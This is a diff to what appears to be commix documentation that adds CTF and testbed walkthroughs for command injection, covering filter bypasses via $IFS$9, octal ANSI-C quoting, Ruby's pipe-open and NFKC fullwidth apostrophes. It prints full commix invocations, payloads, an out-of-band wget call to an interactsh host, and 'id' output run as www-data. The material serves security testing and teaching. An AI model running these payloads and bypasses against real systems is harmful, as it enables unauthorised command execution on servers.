@@ -30,6 +30,12 @@ This document presents a curated collection of commix usage examples targeting v
 | 14 | [Damn Vulnerable GraphQL Application](https://github.com/dolevf/Damn-Vulnerable-GraphQL-Application) | A deliberately vulnerable GraphQL API showcasing injection flaws in both mutations and queries, useful for security testing of modern API frameworks. |
 | 15 | [commix-testbed (XML-based)](https://github.com/commixproject/commix-testbed/blob/master/scenarios/regular/POST/classic_xml.php) | Test environment designed to demonstrate command injection in XML payloads submitted via HTTP requests. |
 | 16 | [Damn Vulnerable Web Sockets](https://github.com/interference-security/DVWS) | A vulnerable web application demonstrating command injection in services accessible only through WebSocket proxies, extending testing capabilities to real-time communication protocols. |
+| 17 | [**YesWeHack Dojo #30: Terminal Isolation**](https://dojo-yeswehack.com/challenge-of-the-month/Dojo-30) | A `sprintf`/`escapeshellarg` logic flaw lets `$(...)` command substitution survive inside a re-quoted `echo`, gated by a filter blocking quotes/backticks/braces and requiring the whole argument stay whitespace-free. |
+| 18 | [**YesWeHack Dojo #36: Shell Escape**](https://www.yeswehack.com/dojo/dojo-ctf-challenge-winners-36) | Chained broken access control (SQL `LIKE` wildcard bypass) and OS command injection, gated by a filter blocking every letter plus `_*^@%+=:,./-`.|
+| 19 | [**YesWeHack Dojo #41: Ruby Treasure**](https://www.yeswehack.com/dojo/dojo-ctf-challenge-winners-41) | A filename filter matches `^[a-zA-Z0-9_-]+$` per line rather than across the whole string, so one clean line anywhere in a multi-line value is enough; Ruby's `IO.read` runs the rest as a shell command when the value starts with `\|`. |
+| 20 | [**YesWeHack Dojo #46: Ghost Whisper**](https://www.yeswehack.com/dojo/dojo-challenge-solution-46) | A `str.replace("'", "_")` filter runs before `unicodedata.normalize("NFKC", ...)`, so a fullwidth apostrophe survives the replace and is folded back into a real `'` afterwards, closing a quote the app wraps the value in. |
+| 21 | [commix-testbed (out-of-band)](https://github.com/commixproject/commix-testbed/blob/master/scenarios/regular/POST/blind.php) | Commix testbed scenario proving execution over an out-of-band (interactsh) channel, for a target whose response never confirms it and never delays. |
+| 22 | [**Root-Me: Command injection - Filter bypass**](https://www.root-me.org/en/Challenges/Web-Server/Command-injection-Filter-bypass) | A blacklist strips `\ $ \| \` ; & < > ]` outright, leaving neither of POSIX shell's two command-substitution syntaxes standing - only a bare newline still separates commands. |
 
 Each example includes:
 - A short explanation of the technique or scenario.
@@ -71,7 +77,12 @@ only when they are asked for.
 - [14. Damn Vulnerable GraphQL Application](#14-damn-vulnerable-graphql-application)
 - [15. commix-testbed (XML-based)](#15-commix-testbed-xml-based)
 - [16. Damn Vulnerable Web Sockets](#16-damn-vulnerable-web-sockets)
-- [17. commix-testbed (out-of-band)](#17-commix-testbed-out-of-band)
+- [17. YesWeHack Dojo #30: Terminal Isolation](#17-yeswehack-dojo-30-terminal-isolation)
+- [18. YesWeHack Dojo #36: Shell Escape](#18-yeswehack-dojo-36-shell-escape)
+- [19. YesWeHack Dojo #41: Ruby Treasure](#19-yeswehack-dojo-41-ruby-treasure)
+- [20. YesWeHack Dojo #46: Ghost Whisper](#20-yeswehack-dojo-46-ghost-whisper)
+- [21. commix-testbed (out-of-band)](#21-commix-testbed-out-of-band)
+- [22. Root-Me: Command injection - Filter bypass](#22-root-me-command-injection---filter-bypass)
 
 
 ---
@@ -99,21 +110,21 @@ python commix.py --url="http://dvwa/vulnerabilities/exec/" \
 ```
 Identified the following injection point with a total of 63 HTTP(S) requests:
 Parameter: ip (POST)
-  * Technique: Results-based
-  * Type: Classic command injection
-  * Payload: LFH;echo ENKIAB$((71+51))$(echo ENKIAB)ENKIAB;
+ * Technique: Results-based
+ * Type: Classic command injection
+ * Payload: LFH;echo ENKIAB$((71+51))$(echo ENKIAB)ENKIAB;
 
-  * Technique: Boolean-based
-  * Type: Blind command injection
-  * Payload: LFH;JVI="$(echo RBZHGX)";if [ ${#JVI} -eq 6 ];then echo LRBUBN;fi;
+ * Technique: Boolean-based
+ * Type: Blind command injection
+ * Payload: LFH;JVI="$(echo RBZHGX)";if [ ${#JVI} -eq 6 ];then echo LRBUBN;fi;
 
-  * Technique: Time-based
-  * Type: Blind command injection
-  * Payload: LFH;JVI=$(echo YNUHNR);JVI1=${#JVI};sleep $((5*(6==$JVI1)));
+ * Technique: Time-based
+ * Type: Blind command injection
+ * Payload: LFH;JVI=$(echo YNUHNR);JVI1=${#JVI};sleep $((5*(6==$JVI1)));
 
-  * Technique: File-based
-  * Type: Blind command injection
-  * Payload: LFH;echo BCYBIS >/var/www/html/BCYBIS.txt;
+ * Technique: File-based
+ * Type: Blind command injection
+ * Payload: LFH;echo BCYBIS >/var/www/html/BCYBIS.txt;
 [23:12:18] [info] Fetching the target environment.
 Web application technology: 'Apache 2.4.25'
 Command shell: 'POSIX'
@@ -137,21 +148,21 @@ python commix.py --url="http://dvwa/vulnerabilities/exec/" \
 ```
 Identified the following injection point with a total of 68 HTTP(S) requests:
 Parameter: ip (POST)
-  * Technique: Results-based
-  * Type: Classic command injection
-  * Payload: JBT&echo STMCMV$((29+26))$(echo STMCMV)STMCMV&
+ * Technique: Results-based
+ * Type: Classic command injection
+ * Payload: JBT&echo STMCMV$((29+26))$(echo STMCMV)STMCMV&
 
-  * Technique: Boolean-based
-  * Type: Blind command injection
-  * Payload: JBT\nHPF="$(echo HDIQHT)"\nif [ ${#HPF} -eq 6 ]\nthen echo UNPHZO\nfi\n
+ * Technique: Boolean-based
+ * Type: Blind command injection
+ * Payload: JBT\nHPF="$(echo HDIQHT)"\nif [ ${#HPF} -eq 6 ]\nthen echo UNPHZO\nfi\n
 
-  * Technique: Time-based
-  * Type: Blind command injection
-  * Payload: JBT\nHPF=$(echo XYODIQ)\nHPF1=${#HPF}\nsleep $((5*(6==$HPF1)))\n
+ * Technique: Time-based
+ * Type: Blind command injection
+ * Payload: JBT\nHPF=$(echo XYODIQ)\nHPF1=${#HPF}\nsleep $((5*(6==$HPF1)))\n
 
-  * Technique: File-based
-  * Type: Blind command injection
-  * Payload: JBT\necho CLXSYI >/var/www/html/CLXSYI.txt\n
+ * Technique: File-based
+ * Type: Blind command injection
+ * Payload: JBT\necho CLXSYI >/var/www/html/CLXSYI.txt\n
 [23:13:09] [info] Fetching the target environment.
 Web application technology: 'Apache 2.4.25'
 Command shell: 'POSIX'
@@ -182,9 +193,9 @@ python commix.py --url="http://dvwa/vulnerabilities/exec/" \
 POST parameter 'ip' is vulnerable. Do you want to keep testing the others (if any)? [y/N] N
 Identified the following injection point with a total of 117 HTTP(S) requests:
 Parameter: ip (POST)
-  * Technique: File-based
-  * Type: Blind command injection
-  * Payload: ABB\necho CNDBTF >/var/www/html/CNDBTF.txt\n
+ * Technique: File-based
+ * Type: Blind command injection
+ * Payload: ABB\necho CNDBTF >/var/www/html/CNDBTF.txt\n
 [23:13:57] [info] Fetching the target environment.
 Web application technology: 'Apache 2.4.25'
 Command shell: 'POSIX'
@@ -304,21 +315,21 @@ parameter is injectable via all four techniques:
 ```text
 Identified the following injection point with a total of 58 HTTP(S) requests:
 Parameter: addr (GET)
-  * Technique: Results-based
-  * Type: Classic command injection
-  * Payload: 127.0.0.1;echo DDKZJD$((7+44))$(echo DDKZJD)DDKZJD;
+ * Technique: Results-based
+ * Type: Classic command injection
+ * Payload: 127.0.0.1;echo DDKZJD$((7+44))$(echo DDKZJD)DDKZJD;
 
-  * Technique: Boolean-based
-  * Type: Blind command injection
-  * Payload: 127.0.0.1&&RNV="$(echo WKNWNY)"&&[ ${#RNV} -eq 6 ]&&:
+ * Technique: Boolean-based
+ * Type: Blind command injection
+ * Payload: 127.0.0.1&&RNV="$(echo WKNWNY)"&&[ ${#RNV} -eq 6 ]&&:
 
-  * Technique: Time-based
-  * Type: Blind command injection
-  * Payload: 127.0.0.1&sleep 0 &&RNV=$(echo LXTHYW)&&RNV1=${#RNV}&&[ 6 -eq $RNV1 ]&&sleep 5&&:
+ * Technique: Time-based
+ * Type: Blind command injection
+ * Payload: 127.0.0.1&sleep 0 &&RNV=$(echo LXTHYW)&&RNV1=${#RNV}&&[ 6 -eq $RNV1 ]&&sleep 5&&:
 
-  * Technique: File-based
-  * Type: Blind command injection
-  * Payload: 127.0.0.1&&echo PBLMZA >/var/www/commix-testbed.com/public_html/PBLMZA.txt&&:
+ * Technique: File-based
+ * Type: Blind command injection
+ * Payload: 127.0.0.1&&echo PBLMZA >/var/www/commix-testbed.com/public_html/PBLMZA.txt&&:
 [23:04:58] [info] Fetching the target environment.
 Web application technology: 'Apache 2.4.7, PHP 5.5.9'
 Command shell: 'POSIX'
@@ -345,21 +356,21 @@ the parameter is injectable via all four techniques:
 ```text
 Identified the following injection point with a total of 162 HTTP(S) requests:
 Parameter: user-agent (HTTP Header)
-  * Technique: Results-based
-  * Type: Classic command injection
-  * Payload: commix/v4.2.dev179 (https://commixproject.com)';echo DXIGYO$((1+80))$(echo DXIGYO)DXIGYO;'
+ * Technique: Results-based
+ * Type: Classic command injection
+ * Payload: commix/v4.2.dev179 (https://commixproject.com)';echo DXIGYO$((1+80))$(echo DXIGYO)DXIGYO;'
 
-  * Technique: Boolean-based
-  * Type: Blind command injection
-  * Payload: commix/v4.2.dev179 (https://commixproject.com)'\nMNR="$(echo WKLLRO)"\n[ ${#MNR} -eq 6 ]\n'
+ * Technique: Boolean-based
+ * Type: Blind command injection
+ * Payload: commix/v4.2.dev179 (https://commixproject.com)'\nMNR="$(echo WKLLRO)"\n[ ${#MNR} -eq 6 ]\n'
 
-  * Technique: Time-based
-  * Type: Blind command injection
-  * Payload: commix/v4.2.dev179 (https://commixproject.com)';MNR=$(echo BJITZX);MNR1=${#MNR};sleep $((5*(6==$MNR1)));'
+ * Technique: Time-based
+ * Type: Blind command injection
+ * Payload: commix/v4.2.dev179 (https://commixproject.com)';MNR=$(echo BJITZX);MNR1=${#MNR};sleep $((5*(6==$MNR1)));'
 
-  * Technique: File-based
-  * Type: Blind command injection
-  * Payload: commix/v4.2.dev179 (https://commixproject.com)';echo TZRSNQ >/var/www/commix-testbed.com/public_html/TZRSNQ.txt;'
+ * Technique: File-based
+ * Type: Blind command injection
+ * Payload: commix/v4.2.dev179 (https://commixproject.com)';echo TZRSNQ >/var/www/commix-testbed.com/public_html/TZRSNQ.txt;'
 [23:05:50] [info] Fetching the target environment.
 Web application technology: 'Apache 2.4.7, PHP 5.5.9'
 Command shell: 'POSIX'
@@ -386,21 +397,21 @@ the parameter is injectable via all four techniques:
 ```text
 Identified the following injection point with a total of 162 HTTP(S) requests:
 Parameter: referer (HTTP Header)
-  * Technique: Results-based
-  * Type: Classic command injection
-  * Payload: http://localhost:8081/scenarios/referer/referer(classic).php';echo KAQPNZ$((22+41))$(echo KAQPNZ)KAQPNZ;'
+ * Technique: Results-based
+ * Type: Classic command injection
+ * Payload: http://localhost:8081/scenarios/referer/referer(classic).php';echo KAQPNZ$((22+41))$(echo KAQPNZ)KAQPNZ;'
 
-  * Technique: Boolean-based
-  * Type: Blind command injection
-  * Payload: http://localhost:8081/scenarios/referer/referer(classic).php'\nJLR="$(echo IOKNTG)"\n[ ${#JLR} -eq 6 ]\n'
+ * Technique: Boolean-based
+ * Type: Blind command injection
+ * Payload: http://localhost:8081/scenarios/referer/referer(classic).php'\nJLR="$(echo IOKNTG)"\n[ ${#JLR} -eq 6 ]\n'
 
-  * Technique: Time-based
-  * Type: Blind command injection
-  * Payload: http://localhost:8081/scenarios/referer/referer(classic).php';JLR=$(echo XWBMRT);JLR1=${#JLR};sleep $((5*(6==$JLR1)));'
+ * Technique: Time-based
+ * Type: Blind command injection
+ * Payload: http://localhost:8081/scenarios/referer/referer(classic).php';JLR=$(echo XWBMRT);JLR1=${#JLR};sleep $((5*(6==$JLR1)));'
 
-  * Technique: File-based
-  * Type: Blind command injection
-  * Payload: http://localhost:8081/scenarios/referer/referer(classic).php';echo IRMRRS >/var/www/commix-testbed.com/public_html/IRMRRS.txt;'
+ * Technique: File-based
+ * Type: Blind command injection
+ * Payload: http://localhost:8081/scenarios/referer/referer(classic).php';echo IRMRRS >/var/www/commix-testbed.com/public_html/IRMRRS.txt;'
 [23:06:29] [info] Fetching the target environment.
 Web application technology: 'Apache 2.4.7, PHP 5.5.9'
 Command shell: 'POSIX'
@@ -438,21 +449,21 @@ confirms the parameter is injectable via all four techniques:
 ```text
 Identified the following injection point with a total of 55 HTTP(S) requests:
 Parameter: addr (POST)
-  * Technique: Results-based
-  * Type: Classic command injection
-  * Payload: ;echo QOKEVQ$((80+62))$(echo QOKEVQ)QOKEVQ;
+ * Technique: Results-based
+ * Type: Classic command injection
+ * Payload: ;echo QOKEVQ$((80+62))$(echo QOKEVQ)QOKEVQ;
 
-  * Technique: Boolean-based
-  * Type: Blind command injection
-  * Payload: ;HKO="$(echo REDWPX)";[ ${#HKO} -eq 6 ];
+ * Technique: Boolean-based
+ * Type: Blind command injection
+ * Payload: ;HKO="$(echo REDWPX)";[ ${#HKO} -eq 6 ];
 
-  * Technique: Time-based
-  * Type: Blind command injection
-  * Payload: ;HKO=$(echo RRFAHH);HKO1=${#HKO};sleep $((5*(6==$HKO1)));
+ * Technique: Time-based
+ * Type: Blind command injection
+ * Payload: ;HKO=$(echo RRFAHH);HKO1=${#HKO};sleep $((5*(6==$HKO1)));
 
-  * Technique: File-based
-  * Type: Blind command injection
-  * Payload: ;echo IENAIP >/var/www/commix-testbed.com/public_html/IENAIP.txt;
+ * Technique: File-based
+ * Type: Blind command injection
+ * Payload: ;echo IENAIP >/var/www/commix-testbed.com/public_html/IENAIP.txt;
 [23:07:14] [info] Fetching the target environment.
 Web application technology: 'Apache 2.4.7, PHP 5.5.9'
 Command shell: 'POSIX'
@@ -503,21 +514,21 @@ the parameter is injectable via all four techniques:
 ```text
 Identified the following injection point with a total of 63 HTTP(S) requests:
 Parameter: addr (POST)
-  * Technique: Results-based
-  * Type: Classic command injection
-  * Payload: PVZ;echo UPEHBS$((43+28))$(echo UPEHBS)UPEHBS;
+ * Technique: Results-based
+ * Type: Classic command injection
+ * Payload: PVZ;echo UPEHBS$((43+28))$(echo UPEHBS)UPEHBS;
 
-  * Technique: Boolean-based
-  * Type: Blind command injection
-  * Payload: PVZ;VHX="$(echo DEKHBS)";if [ ${#VHX} -eq 6 ];then echo MFUNZX;fi;
+ * Technique: Boolean-based
+ * Type: Blind command injection
+ * Payload: PVZ;VHX="$(echo DEKHBS)";if [ ${#VHX} -eq 6 ];then echo MFUNZX;fi;
 
-  * Technique: Time-based
-  * Type: Blind command injection
-  * Payload: PVZ;VHX=$(echo RVMKBG);VHX1=${#VHX};sleep $((5*(6==$VHX1)));
+ * Technique: Time-based
+ * Type: Blind command injection
+ * Payload: PVZ;VHX=$(echo RVMKBG);VHX1=${#VHX};sleep $((5*(6==$VHX1)));
 
-  * Technique: File-based
-  * Type: Blind command injection
-  * Payload: PVZ;echo HOKDZW >/var/www/commix-testbed.com/public_html/HOKDZW.txt;
+ * Technique: File-based
+ * Type: Blind command injection
+ * Payload: PVZ;echo HOKDZW >/var/www/commix-testbed.com/public_html/HOKDZW.txt;
 [23:07:57] [info] Fetching the target environment.
 Web application technology: 'Apache 2.4.7, PHP 5.5.9'
 Command shell: 'POSIX'
@@ -548,7 +559,233 @@ python commix.py --url="http://127.0.0.1:3333/command-execution" \
 
 ---
 
-#### 17. [commix-testbed (out-of-band)](https://github.com/commixproject/commix-testbed/blob/master/scenarios/regular/POST/blind.php)
+#### 17. [YesWeHack Dojo #30: Terminal Isolation](https://dojo-yeswehack.com/challenge-of-the-month/Dojo-30)
+
+A single `output` parameter must read as exactly `"cmd arg"` - the whole raw value is split on
+whitespace, and the request is rejected outright unless that produces exactly two pieces. `arg` then
+has every `"`, `'`, `` ` ``, `{` and `}` replaced with `_`, before being wrapped in
+`escapeshellarg()`. For the `echo` command specifically, the app's own template re-wraps that
+already-single-quoted value inside **double** quotes (`sprintf('echo -n "%s"', $arg)`) - single
+quotes are inert data inside double quotes, but `$(...)` command substitution still expands there,
+so anything shaped like `$(...)` inside `arg` runs for real.
+
+Two things rule out every existing whitespace tamper: `space2ifs` needs the braces in `${IFS}`, which
+this filter blocks like any other brace; `ansiquote`/`ansiquoteoctal` need the single quotes in
+`$'...'`, which this filter blocks too. `space2ifsraw` replaces a space with `$IFS$9` instead - no
+braces, no quotes. `$9` is an empty positional parameter in an ordinary run, so it contributes
+nothing beyond cleanly ending the `$IFS` expansion: without it, `$IFS` run straight into a following
+letter, digit or underscore would be read as a longer, different (and empty) variable name instead.
+
+```bash
+python commix.py --url="http://commix-testbed/scenarios/ctf/dojo30_terminal_isolation.php" \
+--data="output=echo" --tamper="space2ifsraw,cmd2redir" --skip-calc --os-cmd="id"
+```
+
+**PoC (verified against [commix-testbed's own recreation](https://github.com/commixproject/commix-testbed/blob/master/scenarios/ctf/dojo30_terminal_isolation.php)
+of the challenge's filter, the live Dojo target no longer being reachable for automated testing):**
+`--data`'s literal `echo%20` supplies the one real space the "cmd arg" split needs, `*` marks where
+commix's own payload goes (with nothing else around it to keep that payload itself whitespace-free),
+and `--skip-calc` drops the `+` the default proof-of-execution check would otherwise need. Left
+unrestricted, only results-based confirms - boolean/time/file-based all need `${...}`, which the same
+brace block catches:
+
+```text
+Identified the following injection point with a total of 7 HTTP(S) requests:
+Parameter: output (POST)
+ * Technique: Results-based
+ * Type: Classic command injection
+ * Payload: echo ;echo$IFS$9OVJYGY$(echo$IFS$9OVJYGY)OVJYGY;
+[19:44:59] [info] Fetching the target environment.
+Web application technology: 'Apache 2.4.7, PHP 5.5.9'
+Command shell: 'POSIX'
+[19:44:59] [info] Executing operating system command: 'id'.
+Execution output: 'uid=33(www-data) gid=33(www-data) groups=33(www-data)'
+```
+
+> [!NOTE]
+> - `--os-cmd`'s own value is whitespace-free too, once `cmd2redir` rewrites it: `cat<>path` (rather
+>   than `cat path`) opens the path for reading and writing and attaches it as the command's stdin, so
+>   `cat` given no positional argument at all reads it from there instead. This needs the file writable
+>   by the process, not just readable - the tamper is of no use, and a plain `cat path` remains the
+>   right choice, wherever whitespace is not the thing being avoided.
+> - See [Command injection testbeds](Command-injection-testbeds) for the original challenge link.
+
+---
+
+#### 18. [YesWeHack Dojo #36: Shell Escape](https://www.yeswehack.com/dojo/dojo-ctf-challenge-winners-36)
+
+A `cmd` parameter is sanitized by a filter that rejects the request outright if it contains **any
+letter** (`A-Za-z`) or any of `` _*^@%+=:,./- ``. Digits, `$`, `\`, `'`, whitespace and the common
+separators (`;`, `&`, `|`) all pass through untouched.
+
+No existing tamper cleared this: `ansiquote` already hides command names and paths as ANSI-C quoted
+strings, but it uses **hex** escapes (`$'\x63\x61\x74'`) - and the `x` in `\x` is itself a letter, so
+a filter blocking every letter catches it too. `ansiquoteoctal` does the same rewrite with **octal**
+escapes (`$'\143\141\164'`) instead, which spell no letter at all. Combined with the existing
+`--skip-calc` switch (which drops the `+` the default proof-of-execution check would otherwise need),
+this clears the filter with no other technique restriction required - the other three techniques
+fail cleanly on their own, since boolean/time/file-based all need `=` or `-` for assignment and test
+operators that this filter also blocks.
+
+```bash
+python commix.py --url="http://commix-testbed/scenarios/ctf/dojo36_shell_escape.php?cmd=id" \
+--tamper="ansiquoteoctal" --skip-calc --os-cmd="id"
+```
+
+**PoC (verified against [commix-testbed's own recreation](https://github.com/commixproject/commix-testbed/blob/master/scenarios/ctf/dojo36_shell_escape.php)
+of the challenge's filter, the live Dojo target no longer being reachable for automated testing):**
+left unrestricted, only results-based confirms - exactly as expected, since it's the one technique
+whose payload needs neither `=` nor `-`:
+
+```text
+Identified the following injection point with a total of 64 HTTP(S) requests:
+Parameter: cmd (GET)
+ * Technique: Results-based
+ * Type: Classic command injection
+ * Payload: $'\151\144';$'\145\143\150\157' $'\124\123\117\123\131\130'$($'\145\143\150\157' $'\124\123\117\123\131\130')$'\124\123\117\123\131\130';
+
+ * Technique: File-based
+ * Type: Blind command injection
+ * Payload: $'\151\144';$'\145\143\150\157' $'\113\104\101\122\101\132' >$'\057\166\141\162\057\167\167\167\057\150\164\155\154\057\113\104\101\122\101\132\056\164\170\164';
+[19:32:15] [info] Fetching the target environment.
+Web application technology: 'Apache 2.4.7, PHP 5.5.9'
+Command shell: 'POSIX'
+[19:32:15] [info] Executing operating system command: 'id'.
+Execution output: 'uid=33(www-data) gid=33(www-data) groups=33(www-data)'
+```
+
+> [!NOTE]
+> - The challenge also chains a SQL `LIKE`-wildcard authorization bypass ahead of this filter; that
+>   half is a broken-access-control bug, not something a commix tamper addresses.
+> - See [Command injection testbeds](Command-injection-testbeds) for the original challenge link.
+
+---
+
+#### 19. [YesWeHack Dojo #41: Ruby Treasure](https://www.yeswehack.com/dojo/dojo-ctf-challenge-winners-41)
+
+A `page` parameter is validated with `/^[a-zA-Z0-9_-]+$/.match(filename)` before being read as
+`IO.read("#{filename}.erb")`. Ruby's `^`/`$` match at the start and end of every *line*, not of the
+whole string, so `.match` returns true the moment *any one line* of a multi-line value is clean
+alnum - the rest of the value can hold anything. Separately, Ruby's `IO.read`/`IO.popen` treat a
+string starting with `|` as a command to run through a shell, not a filename to open.
+
+Together, a value like `"|cat ../../*.txt\nx"` passes validation (line 2, `"x"`, matches) and then
+runs as a shell command (line 1, after the `|`) - no tamper script is needed, since nothing here
+filters shell metacharacters at all; the whole obstacle is the per-line regex and Ruby's own
+pipe-open convention. Two things make this awkward for a general-purpose tool:
+
+- `|` already sits among commix's own default candidate boundaries (as one of the built-in
+  separators, tried as a prefix from `--level=2` on), so it does get tried automatically - but
+  `--prefix` and an empty original parameter value do not combine cleanly (see the first NOTE
+  below), so it has to be supplied as static content in the URL instead of via `--prefix`.
+- Nothing in commix builds a suffix shaped like "a real newline followed by an innocuous word",
+  because no other target so far has needed one; `--suffix` supplies it directly.
+
+```bash
+python commix.py --url="http://commix-testbed/scenarios/ctf/dojo41_ruby_treasure.rb?page=|" \
+--suffix=$'\nx' --skip-calc --os-cmd="id"
+```
+
+**PoC (verified against [commix-testbed's own recreation](https://github.com/commixproject/commix-testbed/blob/master/scenarios/ctf/dojo41_ruby_treasure.rb)
+of the challenge's `validateFile`/`IO.read` logic, the live Dojo target no longer being reachable for
+automated testing):**
+
+```text
+Identified the following injection point with a total of 151 HTTP(S) requests:
+Parameter: page (GET)
+ * Technique: Results-based
+ * Type: Classic command injection
+ * Payload: |echo OVBWKP$(echo OVBWKP)OVBWKP\nx
+
+ * Technique: Boolean-based
+ * Type: Blind command injection
+ * Payload: |\nISZ="$(echo JOSNGC)"\nif [ ${#ISZ} -eq 6 ]\nthen echo UDRZKJ\nfi\n\nx
+
+ * Technique: Time-based
+ * Type: Blind command injection
+ * Payload: |\nISZ=$(echo EERRER)\nISZ1=${#ISZ}\nsleep $((5*(6==$ISZ1)))\n\nx
+
+ * Technique: File-based
+ * Type: Blind command injection
+ * Payload: |\necho HKIRRM >/var/www/html/HKIRRM.txt\n\nx
+[19:42:50] [info] Fetching the target environment.
+Web application technology: 'Apache 2.4.7, RB'
+Command shell: 'POSIX'
+[19:42:50] [info] Executing operating system command: 'id'.
+Execution output: 'uid=33(www-data) gid=33(www-data) groups=33(www-data)'
+```
+
+> [!NOTE]
+> - `--prefix` on a parameter whose original value is empty does not land as just the prefix: an
+>   empty testable value falls back internally to a single space so the splice logic has something
+>   non-empty to work with, and that placeholder space is sent too, arriving *before* the prefix
+>   (`" |payload"` rather than `"|payload"`). Since `|` has to be the value's very first character
+>   here, the workaround is to write it directly into the URL or POST data next to the injection
+>   marker (`page=|*`) rather than pass it as `--prefix`, which never hits this path since the
+>   parameter then has a non-empty original value (`"|"`) to begin with.
+> - `--technique=r` is not needed for correctness here (nothing blocks the boolean/time/file-based
+>   payloads' own characters); it just narrows a level-1 run to the one technique this PoC cites.
+> - See [Command injection testbeds](Command-injection-testbeds) for the challenge link.
+
+---
+
+#### 20. [YesWeHack Dojo #46: Ghost Whisper](https://www.yeswehack.com/dojo/dojo-challenge-solution-46)
+
+A single `input` parameter is wrapped in single quotes before being run (`echo -n '{msg}' | hexdump`).
+The app defends that quote with `whisperMsg.replace("'", "_")` - but the result is then passed through
+`unicodedata.normalize("NFKC", ...)`, which compatibility-folds a wide range of lookalike characters
+into their plain ASCII form. The fullwidth apostrophe (U+FF07, `＇`) is one of them: it isn't the `'`
+the replace matches, so it passes straight through, and normalization turns it into a real `'`
+afterwards - closing the quote the filter believed it had already neutralized.
+
+No existing tamper does this. `unicodequote` replaces every `'` in the payload with `＇`, so
+whichever prefix commix tries to close the wrapping quote with (`--level=3` already brute-forces a
+bare `'` as one of its standard prefixes) arrives as the fullwidth character and is folded back on the
+server side.
+
+```bash
+python commix.py --url="http://commix-testbed/scenarios/ctf/dojo46_ghost_whisper.py" \
+--data="input=test" --level=3 --tamper="unicodequote" --skip-calc --os-cmd="id"
+```
+
+**PoC (verified against [commix-testbed's own recreation](https://github.com/commixproject/commix-testbed/blob/master/scenarios/ctf/dojo46_ghost_whisper.py)
+of the challenge's filter, the live Dojo target sitting behind an authenticated SPA and no longer
+being reachable for automated testing):** left unrestricted, only results-based confirms, since the
+injection point sits inside a quoted context no other technique's payload accounts for:
+
+```text
+Identified the following injection point with a total of 140 HTTP(S) requests:
+Parameter: input (POST)
+ * Technique: Results-based
+ * Type: Classic command injection
+ * Payload: test＇;echo LVROQI$(echo LVROQI)LVROQI;＇
+
+ * Technique: Boolean-based
+ * Type: Blind command injection
+ * Payload: test＇&&TWJ="$(echo PXXOAX)"&&[ ${#TWJ} -eq 6 ]&&:＇
+
+ * Technique: Time-based
+ * Type: Blind command injection
+ * Payload: test＇&sleep 0 &&TWJ=$(echo AJJFYI)&&TWJ1=${#TWJ}&&[ 6 -eq $TWJ1 ]&&sleep 5&&:＇
+
+ * Technique: File-based
+ * Type: Blind command injection
+ * Payload: HOT＇&&echo BALCPK >/var/www/html/BALCPK.txt&&:＇
+[19:39:13] [info] Fetching the target environment.
+Web application technology: 'Apache 2.4.7, PY'
+Command shell: 'POSIX'
+[19:39:13] [info] Executing operating system command: 'id'.
+Execution output: 'uid=33(www-data) gid=33(www-data) groups=33(www-data)'
+```
+
+> [!NOTE]
+> - The same bypass applies to any target that strips a quote before normalizing the value - not just
+>   this one shape of filter - so `unicodequote` is not specific to the `echo`/`hexdump` context here.
+> - See [Command injection testbeds](Command-injection-testbeds) for the original challenge link.
+
+---
+
+#### 21. [commix-testbed (out-of-band)](https://github.com/commixproject/commix-testbed/blob/master/scenarios/regular/POST/blind.php)
 
 Where the target returns nothing useful and never delays, execution can still be proven through a
 channel other than the HTTP response. With `--oob`, commix registers with an [interactsh](https://github.com/projectdiscovery/interactsh)
@@ -568,9 +805,9 @@ python commix.py --url="http://commix-testbed/scenarios/regular/POST/blind.php" 
 POST parameter 'addr' is vulnerable. Do you want to keep testing the others (if any)? [y/N] N
 Identified the following injection point with a total of 13 HTTP(S) requests:
 Parameter: addr (POST)
-  * Technique: Out-of-band (HTTPS)
-  * Type: Blind command injection
-  * Payload: IUO;wget -qO- https://vb6iktbm81odwp375p582gwedfqhtegrs.oast.fun/VNHJEJ$((1704+7184))VNHJEJ;
+ * Technique: Out-of-band (HTTPS)
+ * Type: Blind command injection
+ * Payload: IUO;wget -qO- https://vb6iktbm81odwp375p582gwedfqhtegrs.oast.fun/VNHJEJ$((1704+7184))VNHJEJ;
 [23:08:58] [info] Fetching the target environment.
 Web application technology: 'Apache 2.4.7, PHP 5.5.9'
 Command shell: 'POSIX'
@@ -583,3 +820,210 @@ Command shell: 'POSIX'
 > - `--oob-transport=dns` falls back to a name lookup where the target has no outbound HTTP(S) egress
 >   but its resolver still reaches the internet. See [Techniques](Techniques) for how output is
 >   recovered over each transport.
+
+---
+
+#### 22. [Root-Me: Command injection - Filter bypass](https://www.root-me.org/en/Challenges/Web-Server/Command-injection-Filter-bypass)
+
+An `ip` parameter is fed to `ping` after `preg_replace()` strips every character in
+`` \ $ | ` ; & < > ] `` outright. That covers both separators (`;`, `&`, `|`) and, critically, both
+of POSIX shell's command-substitution syntaxes at once: `$(...)` needs the `$`, and `` `...` `` needs
+the backtick. A bare newline is not in the blacklist and still separates commands.
+
+Every commix technique's own proof of execution nests one of those two syntaxes somewhere - results-
+based to tell real execution from mere reflection, time-based and out-of-band to compute the delay or
+the proof value they check for - so a filter blocking both defeats them all at once, tampers included:
+a tamper rewrites syntax, it cannot invent a third command-substitution form POSIX shell does not have.
+`--skip-subst` gives the time-based technique a plain, uncomputed `sleep N` instead, and turns its
+false-positive litmus check into an `if test COND` / `then sleep N` / `fi` block - branching on a real
+exit status with nothing but the `test` builtin and a newline, where `[ COND ]` followed by reading
+`$?` would need a `]` and a `$` that this filter blocks just as readily.
+
+```bash
+python commix.py --url="http://commix-testbed/scenarios/ctf/rootme_filter_bypass.php" \
+--data="ip=127.0.0.1*" --technique=t --skip-subst --os="Unix-like"
+```
+
+**PoC (verified against [commix-testbed's own recreation](https://github.com/commixproject/commix-testbed/blob/master/scenarios/ctf/rootme_filter_bypass.php)
+of the challenge's filter, the live Root-Me target sitting behind its own anti-automation front
+door):**
+
+```text
+Identified the following injection point with a total of 85 HTTP(S) requests:
+Parameter: ip (POST)
+ * Technique: Time-based
+ * Type: Blind command injection
+ * Payload: 127.0.0.1\nsleep 5
+[09:58:55] [info] Fetching the target environment.
+Command shell: 'POSIX'
+```
+
+> [!NOTE]
+> - `--skip-subst` only reaches this far: it proves the parameter is vulnerable, but reading a
+>   command's actual output back still needs a computed, character-by-character comparison - which
+>   still needs `$(...)`. `--os-cmd` under this filter fires the command for real (a `sleep`
+>   confirms the shell reached it) but cannot retrieve what it printed; the challenge's own solve
+>   exfiltrates a file as a `curl` request's own body instead of reading output back through the
+>   response at all.
+> - `--technique=t` narrows the run to time-based, since results-based, boolean-based, file-based
